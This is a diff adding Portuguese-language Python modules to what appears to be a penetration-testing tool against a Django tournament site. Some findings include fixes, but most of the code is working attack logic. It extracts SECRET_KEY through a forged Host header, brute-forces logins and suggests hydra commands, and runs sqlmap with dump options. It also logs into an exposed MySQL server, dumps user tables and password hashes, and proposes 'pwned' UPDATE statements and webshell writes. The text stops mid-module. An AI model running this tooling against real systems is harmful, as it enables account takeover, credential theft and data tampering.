+        f.append(common.achado(
+            "info", "Clickjacking mitigado",
+            f"X-Frame-Options: {xfo or '(ausente)'}" + ("" if xfo else " + CSP frame-ancestors"),
+            "A aplicaÃ§Ã£o nÃ£o pode ser embebida em iframes de terceiros.",
+            explorar=[], corrigir=""))
+    else:
+        f.append(common.achado(
+            "baixo", "Sem protecÃ§Ã£o anti-clickjacking",
+            "X-Frame-Options e CSP frame-ancestors ausentes",
+            "BotÃµes podem ser sobrepostos num iframe controlado pelo atacante.",
+            explorar=[f"curl -sI {ctx.base_url}/"],
+            corrigir="X_FRAME_OPTIONS = 'DENY' ou CSP frame-ancestors 'none'"))
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m09_csrf.py
+# ==========================================================
+"""M09 â€” protecÃ§Ã£o CSRF."""
+
+from lib import common
+
+META = {"id": "M09"}
+
+
+def run(ctx):
+    out, f = [], []
+    for caminho, campos in (
+        ("/login/", {"nickname": "x", "password": "y"}),
+        ("/registo/", {"nickname": "x", "email": "a@x.pt", "password": "y"}),
+    ):
+        r = common.http(ctx.url(caminho), "POST", data=campos)
+        out.append(f"{caminho} POST sem token -> {r['status']}")
+        if r["status"] == 403:
+            f.append(common.achado(
+                "info", f"CSRF activo em {caminho}",
+                "POST sem csrfmiddlewaretoken devolve 403",
+                "FormulÃ¡rios protegidos contra submissÃ£o cruzada.",
+                explorar=[], corrigir=""))
+        elif r["status"] in (200, 302):
+            f.append(common.achado(
+                "alto", f"CSRF em falta em {caminho}", "POST sem token aceite",
+                "AcÃ§Ãµes podem ser forÃ§adas a partir de outro site.",
+                explorar=[f"curl -s -X POST {ctx.base_url}{caminho} -d 'nickname=x&password=y'"],
+                corrigir="Garantir {% csrf_token %} e CsrfViewMiddleware."))
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m10_host.py
+# ==========================================================
+"""M10 â€” Host header, DEBUG e SECRET_KEY."""
+
+import re
+
+from lib import common
+
+META = {"id": "M10"}
+
+
+def run(ctx):
+    out, f = [], []
+    r = common.http(ctx.url("/"), host_header="evil.attacker.com", follow=False)
+    out.append(f"Host: evil.attacker.com -> {r['status']}")
+
+    if r["status"] == 400:
+        pagina = r["body"]
+        ctx.evidencia("M10_disallowedhost.html", pagina)
+        out.append("pÃ¡gina de debug guardada em evidencias/M10_disallowedhost.html")
+
+        m = re.search(r"SECRET_KEY\s*[=:]\s*['\"]?([\w\-+#!^()@$%&*=.]{30,})", pagina)
+        if m:
+            chave = m.group(1)
+            out.append(f"SECRET_KEY EXTRAÃDA: {chave}")
+            f.append(common.achado(
+                "alto", "SECRET_KEY exposta numa pÃ¡gina de erro",
+                f"SECRET_KEY = {chave[:18]}â€¦ ({len(chave)} chars)",
+                "Com a chave e DEBUG=True forjam-se tokens assinados: reset de password, "
+                "signed cookies e mensagens.",
+                explorar=[f"curl -s -H 'Host: evil.attacker.com' {ctx.base_url}/ | grep -o 'SECRET_KEY[^<]*'",
+                          "python3 -c \"from django.core import signing; print(signing.dumps({'uid':1}, key='CHAVE'))\""],
+                corrigir="DEBUG=False e SECRET_KEY em variÃ¡vel de ambiente."))
+
+        if "DEBUG = True" in pagina or ("DEBUG" in pagina and "True" in pagina):
+            f.append(common.achado(
+                "alto", "DEBUG=True em produÃ§Ã£o",
+                "PÃ¡gina 400 expÃµe settings, ALLOWED_HOSTS e traceback",
+                "Cada erro entrega caminhos internos, SQL e variÃ¡veis locais.",
+                explorar=[f"curl -s -H 'Host: x.tld' {ctx.base_url}/ | head -50"],
+                corrigir="DEBUG = False; servir erros estÃ¡ticos."))
+    else:
+        f.append(common.achado("info", "Host header validado",
+                               f"host desconhecido -> {r['status']}", "Sem host injection",
+                               explorar=[], corrigir=""))
+
+    r2 = common.http(ctx.url("/"), extra_headers={"X-Forwarded-Host": "evil.attacker.com"})
+    out.append(f"X-Forwarded-Host -> {r2['status']}")
+    if r2["status"] == 200:
+        f.append(common.achado(
+            "baixo", "X-Forwarded-Host aceite", "cabeÃ§alho aceite sem validaÃ§Ã£o",
+            "Com cache/CDN Ã  frente permite envenenar links absolutos.",
+            explorar=[f"curl -s -H 'X-Forwarded-Host: evil.attacker.com' {ctx.base_url}/ | head -20"],
+            corrigir="USE_X_FORWARDED_HOST = True sÃ³ atrÃ¡s de proxy de confianÃ§a."))
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m11_debug.py
+# ==========================================================
+"""M11 â€” tracebacks e DEBUG via 500."""
+
+import re
+
+from lib import common
+
+META = {"id": "M11"}
+
+
+def run(ctx):
+    out, f = [], []
+
+    r = common.post_form(ctx, "/admin/login/",
+                         {"username": "audit", "password": "audit", "next": "/admin/"},
+                         follow=False)
+    out.append(f"POST /admin/login/ -> {r['status']} ({len(r['body'])}B)")
+
+    if r["status"] == 500:
+        pag = r["body"]
+        ctx.evidencia("M11_traceback_admin.html", pag)
+        exc = re.search(r"<title>(.*?)</title>", pag, re.S)
+        tipo = re.search(r"(django\.[\w.]+(?:Error|Exception)|[\w]+Error)", pag)
+        sql = re.findall(r"(SELECT .{0,160})", pag)
+        out.append("excepÃ§Ã£o: " + (tipo.group(1) if tipo else "?"))
+        out.append("tÃ­tulo: " + (exc.group(1).strip()[:200] if exc else "?"))
+
+        f.append(common.achado(
+            "alto", "Painel /admin/ rebenta com 500 no login",
+            f"POST /admin/login/ -> 500; excepÃ§Ã£o {tipo.group(1) if tipo else 'nÃ£o identificada'}; "
+            "traceback completo guardado em evidencias/M11_traceback_admin.html",
+            "O admin estÃ¡ inutilizÃ¡vel (nÃ£o hÃ¡ gestÃ£o de utilizadores/torneios pelo Django admin) "
+            "e cada tentativa devolve stack trace com SQL e variÃ¡veis locais.",
+            explorar=[f"curl -s -X POST {ctx.base_url}/admin/login/ -d 'username=a&password=b' | head -80"],
+            corrigir="Causa provÃ¡vel: AUTH_USER_MODEL nÃ£o definido e 'Utilizador' nÃ£o herda "
+                     "AbstractBaseUser, logo authenticate() falha. Definir "
+                     "AUTH_USER_MODEL='core.Utilizador' + criar superuser, ou usar "
+                     "django.contrib.auth.models.User."))
+
+        if sql:
+            out.append("SQL visÃ­vel no traceback: " + sql[0])
+            f.append(common.achado(
+                "medio", "Queries SQL expostas no erro",
+                sql[0][:160], "Revela esquema de tabelas e colunas reais.",
+                explorar=[f"curl -s -X POST {ctx.base_url}/admin/login/ -d 'username=a&password=b' | grep -o 'SELECT [^<]*' | head"],
+                corrigir="DEBUG=False e logging de SQL desligado em produÃ§Ã£o."))
+
+    for p in ("/torneios/999999999999999999999/", "/torneios/abc/"):
+        rr = common.http(ctx.url(p))
+        out.append(f"{p} -> {rr['status']}")
+
+    r2 = common.post_form(ctx, "/registo/", {
+        "nickname": "A" * 300, "email": "overflow@audit.pt", "password": "x"}, follow=False)
+    out.append(f"registo com nickname de 300 chars (max_length=50) -> {r2['status']}")
+    if r2["status"] in (200, 302):
+        f.append(common.achado(
+            "baixo", "Sem validaÃ§Ã£o de tamanho no registo",
+            "nickname de 300 caracteres (limite 50) Ã© aceite sem erro",
+            "Dados truncados/desalinhados na BD; layout quebra em listagens.",
+            explorar=[f"curl -s -X POST {ctx.base_url}/registo/ "
+                      f"-d \"nickname={'A' * 300}\" -d 'email=a@a.pt' -d 'password=x'"],
+            corrigir="Validar com forms.Form/ModelForm (max_length) em vez de request.POST directo."))
+
+    if not f:
+        f.append(common.achado("info", "Sem exposiÃ§Ã£o de debug", "sem 500 nem traceback",
+                               "Erros contidos", explorar=[], corrigir=""))
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m12_files.py
+# ==========================================================
+from lib import common
+
+"""M12 â€” ficheiros e artefactos sensÃ­veis."""
+
+from lib import common
+
+META = {"id": "M12"}
+
+ALVOS = ["/settings.py", "/nexus_arena/settings.py", "/nexus_arena/nexus_arena/settings.py",
+         "/core/views.py", "/manage.py", "/.env", "/.git/HEAD", "/db.sqlite3",
+         "/bd_torneios.sql", "/backup.sql", "/requirements.txt", "/robots.txt",
+         "/static/admin/css/base.css", "/media/"]
+
+def run(ctx):
+    out, f, hits = [], [], []
+    for a in ALVOS:
+        r = common.http(ctx.url(a), follow=False)
+        out.append(f"{r['status']:3} {len(r['body']):7}B {a}")
+        if r["status"] == 200 and len(r["body"]) > 30:
+            hits.append(a)
+            if "SECRET_KEY" in r["body"]:
+                f.append(common.achado(
+                    "crit", "CÃ³digo-fonte de settings.py servido",
+                    f"{a} -> 200 com SECRET_KEY",
+                    "ConfiguraÃ§Ã£o completa (BD, chave, apps) exposta por HTTP.",
+                    explorar=[f"curl -s {ctx.base_url}{a}"],
+                    corrigir="Servir sÃ³ /static/ via whitenoise/nginx."))
+    if not hits:
+        f.append(common.achado(
+            "info", "Sem ficheiros de cÃ³digo expostos",
+            "todos os alvos testados devolvem 404",
+            "Bom â€” a raiz do projecto nÃ£o estÃ¡ montada.",
+            explorar=[], corrigir=""))
+    elif not f:
+        f.append(common.achado(
+            "baixo", "Recursos acessÃ­veis sem interesse directo",
+            ", ".join(hits), "InventÃ¡rio de estÃ¡ticos e pÃ¡ginas de exemplo.",
+            explorar=[f"curl -s {ctx.base_url}{hits[0]}"], corrigir=""))
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m13_paths.py
+# ==========================================================
+"""M13 â€” descoberta de caminhos Django."""
+
+import os
+import queue
+import threading
+
+from lib import common
+
+META = {"id": "M13"}
+BASE = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
+RUIDO = {"logout", "admin/logout"}
+
+
+def run(ctx):
+    with open(os.path.join(BASE, "wordlists", "django_paths.txt"), encoding="utf-8") as fh:
+        palavras = [l.strip() for l in fh if l.strip()]
+
+    fila, achados, lock = queue.Queue(), [], threading.Lock()
+    for p in palavras:
+        fila.put(p)
+
+    def worker():
+        while True:
+            try:
+                p = fila.get_nowait()
+            except queue.Empty:
+                return
+            r = common.http(ctx.url(p))
+            if r["status"] in (200, 401, 403):
+                with lock:
+                    achados.append((r["status"], p.strip("/"), len(r["body"])))
+            fila.task_done()
+
+    ts = [threading.Thread(target=worker, daemon=True) for _ in range(12)]
+    [t.start() for t in ts]
+    [t.join(timeout=150) for t in ts]
+
+    achados.sort()
+    out = [f"{s} {n:7}B /{p}" for s, p, n in achados]
+    f = []
+    publicos = [p for s, p, n in achados if s == 200 and p and p not in RUIDO]
+    if publicos:
+        f.append(common.achado(
+            "medio", "Endpoints acessÃ­veis sem sessÃ£o",
+            ", ".join("/" + p for p in publicos),
+            "Cada endpoint Ã© superfÃ­cie de ataque; /teste/ e /comunidade/ "
+            "entregam dados de BD sem login.",
+            explorar=[f"curl -s {ctx.base_url}/{p}" for p in publicos[:3]],
+            corrigir="Rever o que deve ser pÃºblico e aplicar @login_required."))
+    if not achados:
+        f.append(common.achado("info", "Sem caminhos extra", "sÃ³ as rotas conhecidas",
+                               "", explorar=[], corrigir=""))
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m14_admin.py
+# ==========================================================
+"""M14 â€” painel /admin/."""
+
+from lib import common
+
+META = {"id": "M14"}
+
+
+def run(ctx):
+    out, f = [], []
+    r = common.http(ctx.url("/admin/"), follow=False)
+    loc = r["headers"].get("Location", "")
+    out.append(f"/admin/ -> {r['status']} {loc}")
+
+    rl = common.http(ctx.url("/admin/login/"))
+    django = "Django" in rl["body"] or "csrfmiddlewaretoken" in rl["body"]
+    out.append(f"/admin/login/ -> {rl['status']} (django={django})")
+
+    if r["status"] in (200, 302) or rl["status"] == 200:
+        f.append(common.achado(
+            "medio", "Painel de administraÃ§Ã£o exposto",
+            f"/admin/ responde {r['status']}; login acessÃ­vel em /admin/login/",
+            "Interface de gestÃ£o do Django ao alcance da rede; alvo de brute force "
+            "e de exploits de admin.",
+            explorar=[f"curl -s {ctx.base_url}/admin/login/ | grep -o 'csrfmiddlewaretoken'",
+                      f"hydra -l admin -P rockyou.txt {ctx.host} http-post-form "
+                      f"'/admin/login/:username=^USER^&password=^PASS^&csrfmiddlewaretoken=TOK:"
+                      f"F=Please enter the correct'"],
+            corrigir=""))
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m15_dump.py
+# ==========================================================
+"""M15 â€” dados servidos sem autenticaÃ§Ã£o."""
+
+import re
+
+from lib import common
+
+META = {"id": "M15"}
+
+
+def run(ctx):
+    out, f = [], []
+
+    r = common.http(ctx.url("/teste/"))
+    out.append(f"/teste/ -> {r['status']} ({len(r['body'])}B)")
+
+    if r["status"] == 200:
+        ctx.evidencia("M15_teste_dump.html", r["body"])
+        linhas = re.findall(r"<tr>(.*?)</tr>", r["body"], re.S)
+        dados = []
+        for l in linhas:
+            cels = [re.sub("<[^>]+>", "", c).strip()
+                    for c in re.findall(r"<td>(.*?)</td>", l, re.S)]
+            if cels:
+                dados.append(" | ".join(cels))
+        out.append(f"linhas: {len(dados)}")
+        out += ["  " + d for d in dados]
+
+        if dados:
+            f.append(common.achado(
+                "alto", "/teste/ despeja a base de dados sem login",
+                f"{len(dados)} registos de equipas (id, nome, tag, paÃ­s, V/D) legÃ­veis por visitante",
+                "Reconhecimento gratuito: nomes reais de equipas e histÃ³rico competitivo. "
+                "Ã‰ o mesmo ORM que alimenta a app, logo confirma tabelas e colunas.",
+                explorar=[f"curl -s {ctx.base_url}/teste/ | grep -o '<td>[^<]*</td>'"],
+                corrigir="Colocar /teste/ atrÃ¡s de login ou desactivar em produÃ§Ã£o."))
+        else:
+            f.append(common.achado(
+                "baixo", "/teste/ responde 200 mas sem linhas",
+                "nenhum <td> extraÃ­do",
+                "A rota existe; o template pode ter mudado de estrutura.",
+                explorar=[f"curl -s {ctx.base_url}/teste/ | head -60"],
+                corrigir="Confirmar o template e ajustar o parser."))
+
+    r2 = common.http(ctx.url("/comunidade/"))
+    out.append(f"/comunidade/ -> {r2['status']}")
+    if r2["status"] == 200:
+        emails = set(re.findall(r"[\w.+-]+@[\w-]+\.[\w.]+", r2["body"]))
+        out.append(f"emails visÃ­veis: {len(emails)}")
+        f.append(common.achado(
+            "medio", "/comunidade/ expÃµe jogadores e equipas sem login",
+            "nicknames, elo e tags de todas as equipas visÃ­veis",
+            "Lista pronta para brute force (nicknames vÃ¡lidos) e para engenharia social.",
+            explorar=[f"curl -s {ctx.base_url}/comunidade/ | grep -o '<td><strong>[^<]*'"],
+            corrigir="AceitÃ¡vel, mas documentar o que Ã© pÃºblico."))
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m16_enum.py
+# ==========================================================
+"""M16 â€” enumeraÃ§Ã£o de contas."""
+
+import random
+
+from lib import common
+
+META = {"id": "M16"}
+
+
+def _login(ctx, user, pw):
+    r = common.post_form(ctx, "/login/", {"nickname": user, "password": pw}, follow=False)
+    return any(c.startswith("sessionid") for c in r.get("set_cookie", []))
+
+
+def _probe(ctx, nick):
+    pw = "Nx%06d" % random.randint(100000, 999999)
+    common.post_form(ctx, "/registo/",
+                     {"nickname": nick, "email": f"{nick}{random.randint(1,9999)}@audit.pt",
+                      "password": pw}, follow=False)
+    return not _login(ctx, nick, pw)
+
+
+def run(ctx):
+    out, f = [], []
+    admin = _probe(ctx, "admin")
+    livre = "probe%d" % random.randint(100000, 999999)
+    novo = _probe(ctx, livre)
+    out += [f"'admin' existe -> {admin}", f"'{livre}' (novo) existe -> {novo}"]
+
+    if admin and not novo:
+        f.append(common.achado(
+            "medio", "EnumeraÃ§Ã£o de contas por nickname",
+            f"admin=True, {livre}=False â€” orÃ¡culo registo+login por sessionid",
+            "Confirma contas existentes antes de atacar a password; nicknames "
+            "vÃ¡lidos colhem-se em /comunidade/.",
+            explorar=[f"curl -s -X POST {ctx.base_url}/registo/ "
+                      f"-d 'nickname=admin&email=x@x.pt&password=Nx1'",
+                      f"curl -c j -X POST {ctx.base_url}/login/ -d 'nickname=admin&password=Nx1'",
+                      "# sessionid presente = conta nova; ausente = jÃ¡ existia"],
+            corrigir=""))
+    elif admin and novo:
+        f.append(common.achado(
+            "baixo", "EnumeraÃ§Ã£o inconclusiva â€” login nÃ£o confirma",
+            f"admin={admin}, {livre}={novo}: ambos deram 'existe'",
+            "O orÃ¡culo registo+login nÃ£o estÃ¡ a autenticar; sem credenciais "
+            "vÃ¡lidas o M16 nÃ£o distingue os casos.",
+            explorar=["correr M19 e reutilizar uma credencial em M17"], corrigir=""))
+    else:
+        f.append(common.achado(
+            "info", "Sem enumeraÃ§Ã£o por nickname", f"admin={admin}, {livre}={novo}",
+            "", explorar=[], corrigir=""))
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m17_brute.py
+# ==========================================================
+"""M17 â€” credenciais de aplicaÃ§Ã£o: verificaÃ§Ã£o e brute force."""
+
+import os
+import time
+import re
+HASH = re.compile(r"^(pbkdf2_|argon2|\$2[aby]\$|\$argon2|\$pbkdf2|\*[0-9A-F]{40})")
+
+from lib import common, config
+
+META = {"id": "M17"}
+BASE = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
+USERS = ["admin", "administrador", "teste", "nexus", "root", "player", "gestor"]
+
+
+def _login(ctx, user, pw):
+    r = common.post_form(ctx, "/login/", {"nickname": user, "password": pw}, follow=False)
+    return any(c.startswith("sessionid") for c in r.get("set_cookie", [])), r
+
+
+def run(ctx):
+    out, f = [], []
+    t0 = time.perf_counter()
+
+    creds = ctx.state.get("creds")
+    if creds and HASH.match(str(creds[1])):
+        ok, _ = _login(ctx, *creds)
+        out.append(f"credencial da BD {creds[0]}:{creds[1]} -> {'ACEITE' if ok else 'recusada'}")
+        if ok:
+            f.append(common.achado(
+                "crit", f"Login vÃ¡lido confirmado: {creds[0]} / {creds[1]}",
+                "obtida em M19 e aceite em POST /login/ (sessionid devolvido)",
+                "Conta real autenticada: dados privados, acÃ§Ãµes autenticadas e, "
+                "se for admin, gestÃ£o total.",
+                explorar=[f"curl -c j -s {ctx.base_url}/login/ >/dev/null",
+                          f"curl -b j -X POST {ctx.base_url}/login/ "
+                          f"-d 'csrfmiddlewaretoken=TOKEN&nickname={creds[0]}&password={creds[1]}'"],
+                corrigir=""))
+            return common.resultado("\n".join(out), f)
+        creds = None
+
+    with open(os.path.join(BASE, "wordlists", "passwords.txt"), encoding="utf-8") as fh:
+        pwds = [l.strip() for l in fh if l.strip()][:config.BRUTE_LIMIT]
+
+    tent, achado = 0, None
+    for user in USERS:
+        for pw in pwds:
+            ok, _ = _login(ctx, user, pw)
+            tent += 1
+            if ok:
+                achado = (user, pw)
+                break
+            if tent >= config.BRUTE_LIMIT:
+                break
+        if achado or tent >= config.BRUTE_LIMIT:
+            break
+
+    dur = round(time.perf_counter() - t0, 2)
+    out.append(f"{tent} tentativas em {dur}s ({round(tent / max(dur, .01), 1)} req/s)")
+
+    if achado:
+        ctx.state["creds"] = achado
+        f.append(common.achado(
+            "crit", f"Credenciais vÃ¡lidas: {achado[0]} / {achado[1]}",
+            f"sessionid obtido apÃ³s {tent} tentativa(s)",
+            "Entrada na aplicaÃ§Ã£o como utilizador real.",
+            explorar=[f"curl -c j -s {ctx.base_url}/login/ >/dev/null"],
+            corrigir=""))
+        f.append(common.achado(
+            "alto", "Login sem rate limiting nem lockout",
+            f"{tent} tentativas sem throttling",
+            "DicionÃ¡rio completo Ã© viÃ¡vel contra qualquer conta.",
+            explorar=["hydra -l admin -P rockyou.txt " + ctx.host +
+                      " http-post-form '/login/:nickname=^USER^&password=^PASS^:F=Credenciais'"],
+            corrigir=""))
+    else:
+        f.append(common.achado(
+            "alto", "Nenhuma credencial fraca na lista", f"{tent} tentativas sem sucesso",
+            "Passwords fora do dicionÃ¡rio comum; falta a via pela BD (M19).",
+            explorar=["correr M19 primeiro e reutilizar as passwords obtidas"], corrigir=""))
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m18_sqlmap.py
+# ==========================================================
+"""M18 â€” sqlmap."""
+
+import os
+import shutil
+
+from lib import common
+
+META = {"id": "M18"}
+
+
+def run(ctx):
+    out, f = [], []
+    if not shutil.which("sqlmap"):
+        return common.resultado("sqlmap ausente", [common.achado(
+            "info", "sqlmap nÃ£o instalado", "apt install sqlmap", "",
+            explorar=[], corrigir="")])
+
+    cookie, tok, _ = common.csrf("/login/", ctx)
+    base = ["sqlmap", "--batch", "--level", "4", "--risk", "2",
+            "--timeout", "12", "--retries", "1",
+            "--output-dir", os.path.join(ctx.logdir, "sqlmap")]
+
+    testes = [
+        ("GET /torneios/1/", base + ["-u", ctx.url("/torneios/1/*")]),
+        ("POST /login/ nickname", base + [
+            "-u", ctx.url("/login/"),
+            "--data", f"csrfmiddlewaretoken={tok or ''}&nickname=admin&password=x",
+            "--csrf-token", "csrfmiddlewaretoken",
+            "--cookie", f"csrftoken={cookie or ''}",
+            "-p", "nickname"]),
+    ]
+
+    for nome, cmd in testes:
+        ctx.cmd(" ".join(cmd))
+        _, o, _ = common.sh(cmd, timeout=420)
+        o = str(o or "")
+        out.append(f"--- {nome}\n{o[-4000:]}")
+        if "is vulnerable" in o:
+            linha = next(l for l in o.splitlines() if "vulnerable" in l)
+            f.append(common.achado(
+                "alto", f"InjecÃ§Ã£o SQL em {nome}", linha[:200],
+                "ExtracÃ§Ã£o directa da BD por HTTP, sem depender do 3306 exposto.",
+                explorar=[" ".join(cmd) + " --dbs", " ".join(cmd) + " --dump"],
+                corrigir=""))
+
+    if not f:
+        f.append(common.achado(
+            "info", "Sem injecÃ§Ã£o SQL pelo HTTP",
+            "path inteiro e POST nickname testados a --level 4 --risk 2",
+            "A ORM parametriza; a via de dados Ã© a porta 3306 (M19).",
+            explorar=[], corrigir=""))
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m19_mysql.py
+# ==========================================================
+"""M19 â€” MySQL/MariaDB: credenciais, esquema, dump, cracking e RCE."""
+
+import os
+import re
+import shutil
+import time
+
+from lib import common, config
+
+META = {"id": "M19"}
+
+HASH = re.compile(r"^(pbkdf2_|argon2|\$2[aby]\$|\$argon2|\$pbkdf2|\*[0-9A-F]{40})")
+TEMPO = re.compile(r"^\d+\.\d+$")
+
+
+def _s(v):
+    return "" if v is None else str(v)
+
+
+def _limpo(txt):
+    return [l for l in _s(txt).splitlines() if l.strip() and not TEMPO.match(l.strip())]
+
+
+def _mysql(ctx, user, pw, sql, extra=()):
+    cmd = ["mysql", "-h", ctx.target, "-P", str(config.MYSQL_PORT), "-u", user]
+    if pw:
+        cmd.append(f"-p{pw}")
+    cmd += ["--protocol=TCP", "--connect-timeout=10", "--skip-ssl",
+            "-N", "-B", *extra, "-e", sql]
+    try:
+        rc, o, e = common.sh(cmd, timeout=40)
+    except Exception as ex:
+        return 99, str(ex)
+    return rc, (_s(o) + _s(e)).strip()
+
+
+def _primeira(txt):
+    linhas = _limpo(txt)
+    return linhas[0].strip() if linhas else ""
+
+
+def run(ctx):
+    out, f = [], []
+    if not common.tcp_open(ctx.target, config.MYSQL_PORT):
+        return common.resultado("3306 fechada", [common.achado(
+            "info", "MySQL nÃ£o exposto", "porta fechada a partir desta rede", "",
+            explorar=[], corrigir="")])
+
+    f.append(common.achado(
+        "medio", "ServiÃ§o MySQL acessÃ­vel na rede",
+        f"TCP {ctx.target}:{config.MYSQL_PORT} aceita ligaÃ§Ã£o",
+        "Alvo de brute force; se autenticar, dÃ¡ acesso a todas as tabelas.",
+        explorar=[f"nc -zv {ctx.target} {config.MYSQL_PORT}",
+                  f"nmap -p{config.MYSQL_PORT} --script mysql-enum,mysql-users {ctx.target}"],
+        corrigir=""))
+
+    creds = None
+    for user, pw in config.DB_USERS:
+        rc, txt = _mysql(ctx, user, pw, "SELECT 1;")
+        out.append(f"[{user}:{pw or '(vazio)'}] rc={rc} {_primeira(txt)}")
+        if rc == 0:
+            creds = (user, pw)
+            break
+        if "1130" in txt:
+            out.append("  -> host de origem nÃ£o autorizado")
+        elif "1045" in txt:
+            out.append("  -> password recusada")
+
+    if not creds:
+        f.append(common.achado(
+            "medio", "MySQL exposto mas recusado remotamente",
+            "1045 (password) ou 1130 (host) em todas as tentativas",
+            "A porta aberta permite brute force; com shell no host ou tÃºnel SSH, "
+            "o root sem password entrega a BD.",
+            explorar=[f"nmap -p{config.MYSQL_PORT} --script mysql-brute "
+                      f"--script-args userdb=users.txt,passdb=pass.txt {ctx.target}",
+                      f"ssh -L 3306:127.0.0.1:3306 utilizador@{ctx.target}"],
+            corrigir=""))
+        return common.resultado("\n".join(out), f)
+
+    user, pw = creds
+    ctx.state["db"] = creds
+    out.append(f"\n*** AUTENTICADO como {user} ***")
+    f.append(common.achado(
+        "crit", f"AutenticaÃ§Ã£o directa no MySQL ({user})",
+        "aceite sem password" if not pw else f"credencial {user} aceite",
+        "Leitura e escrita de toda a BD. Permite dump, alteraÃ§Ã£o de dados e, "
+        "com FILE, escrita de webshell.",
+        explorar=[f"mysql -h {ctx.target} -u {user} -D {config.DB_NAME} -e 'show tables;'"],
+        corrigir=""))
+
+    for nome, q in (("versÃ£o", "SELECT VERSION(), @@version_compile_os, @@datadir;"),
+                    ("privilÃ©gios", "SHOW GRANTS FOR CURRENT_USER();"),
+                    ("bases", "SHOW DATABASES;")):
+        rc, txt = _mysql(ctx, user, pw, q)
+        out.append(f"\n>>> {nome}\n{txt}")
+        if nome == "privilÃ©gios" and "ALL PRIVILEGES ON *.*" in txt:
+            f.append(common.achado(
+                "crit", "root com GRANT ALL em *.*", txt.replace("\n", " ")[:200],
+                "PrivilÃ©gio total: CREATE USER, DROP de bases e FILE para "
+                "leitura/escrita de ficheiros.",
+                explorar=[f"mysql -h {ctx.target} -u {user} -e 'SHOW GRANTS;'"],
+                corrigir=""))
+
+    # secure_file_priv: NULL e '' significam SEM restriÃ§Ã£o
+    rc, sfc_txt = _mysql(ctx, user, pw, "SELECT @@secure_file_priv;")
+    sfc = _primeira(sfc_txt)
+    livre = sfc in ("", "NULL")
+    out.append(f"\n>>> secure_file_priv = {sfc!r} ({'SEM restriÃ§Ã£o' if livre else 'limitado'})")
+    if livre:
+        f.append(common.achado(
+            "alto", "secure_file_priv sem restriÃ§Ã£o",
+            f"valor {sfc!r} â€” qualquer directÃ³rio Ã© escrevÃ­vel",
+            "Habilita INTO OUTFILE para fora do datadir: webshell no document root.",
+            explorar=[f"mysql -h {ctx.target} -u {user} -e 'SELECT @@secure_file_priv;'"],
+            corrigir=""))
+    else:
+        out.append(f"  escrita confinada a {sfc}")
+
+    tabelas = _limpo(_mysql(ctx, user, pw, f"SHOW TABLES FROM {config.DB_NAME};")[1])
+    out.append(f"\n>>> tabelas ({len(tabelas)})\n" + "\n".join(tabelas))
+
+    if "test" in _limpo(_mysql(ctx, user, pw, "SHOW DATABASES;")[1]):
+        _mysql(ctx, user, pw,
+               "CREATE TABLE IF NOT EXISTS test.nx_probe (id INT, marca VARCHAR(32));")
+        _mysql(ctx, user, pw,
+               "INSERT INTO test.nx_probe VALUES (1, 'nexus');")
+        rc, cnt = _mysql(ctx, user, pw, "SELECT COUNT(*) FROM test.nx_probe;")
+        out.append(f"\n>>> escrita (test.nx_probe) -> {_primeira(cnt)} linha(s)")
+        if _primeira(cnt) == "1":
+            f.append(common.achado(
+                "alto", "Escrita confirmada na base de dados",
+                "CREATE + INSERT em test.nx_probe -> 1 linha",
+                "Confirma capacidade de alterar dados de produÃ§Ã£o: elo, resultados, torneios.",
+                explorar=[f"mysql -h {ctx.target} -u {user} -D {config.DB_NAME} "
+                          f"-e \"UPDATE utilizadores SET nickname='pwned' WHERE id=1;\"",
+                          f"mysql -h {ctx.target} -u {user} -D {config.DB_NAME} "
+                          f"-e \"INSERT INTO torneios (nome) VALUES ('pwned');\""],
+                corrigir=""))
+        _mysql(ctx, user, pw, "DROP TABLE test.nx_probe;")
+
+    hashes = []
+    for tab in tabelas:
+        if not any(k in tab.lower() for k in ("utilizador", "user", "jogador", "membro")):
+            continue
+        nomes = [l.split("\t")[0] for l in
+                 _limpo(_mysql(ctx, user, pw, f"SHOW COLUMNS FROM {config.DB_NAME}.{tab};")[1])]
+        out.append(f"\n>>> colunas {tab}: {nomes}")
+
+        pw_col = next((c for c in nomes
+                       if c.lower() in ("password", "palavra_passe", "pass", "hash")), None)
+        if not pw_col:
+            continue
+
+        uteis = [c for c in nomes if c.lower() in
+                 ("id", "nickname", "email", "nome", "nome_real", "steam_id", "elo")]
+        uteis.append(pw_col)
+        rc, dados = _mysql(ctx, user, pw,
+                           f"SELECT {','.join(uteis)} FROM {config.DB_NAME}.{tab} LIMIT 60;")
+        out.append(f">>> dump {tab}\n{dados}")
+        if rc != 0 or not dados:
+            continue
+        ctx.evidencia(f"M19_{tab}.txt", dados)
+
+        linhas = [l.split("\t") for l in _limpo(dados)]
+        pos = uteis.index(pw_col)
+        nick_pos = uteis.index("nickname") if "nickname" in uteis else 0
+
+        claras = [(l[nick_pos], l[pos]) for l in linhas
+                  if len(l) > pos and l[pos] and not HASH.match(l[pos].strip())]
+        cifradas = [(l[nick_pos], l[pos]) for l in linhas
+                    if len(l) > pos and l[pos] and HASH.match(l[pos].strip())]
+
+        if claras:
+            f.append(common.achado(
+                "crit", f"Passwords em TEXTO LIMPO em {tab}",
+                f"{len(claras)} registos: " + ", ".join(f"{n}:{p}" for n, p in claras[:5]),
+                "Contas imediatamente utilizÃ¡veis, sem cracking.",
+                explorar=[f"mysql -h {ctx.target} -u {user} -D {config.DB_NAME} "
+                          f"-e 'SELECT nickname,{pw_col} FROM {tab};'"],
+                corrigir=""))
+            ctx.state["creds"] = claras[0]
+
+        if cifradas:
